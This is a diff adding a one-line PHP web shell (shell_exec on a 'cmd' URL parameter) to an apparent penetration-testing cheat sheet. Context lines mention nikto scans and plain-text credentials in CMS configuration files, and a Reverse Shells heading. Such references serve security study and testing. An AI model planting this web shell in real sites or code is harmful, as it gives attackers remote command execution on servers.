@@ -56,6 +56,11 @@ nikto -h [target ip][optional: port] » Default is port 80
 ```
 * Joomla, Wordpress, and other web dev apps often hold credentials in plain text in php files such as configuration.php
 
+_PHP Web Shell__
+```php
+echo shell_exec($_GET['cmd']);
+```
+
 __Reverse Shells__
 * bash
 ```sh 
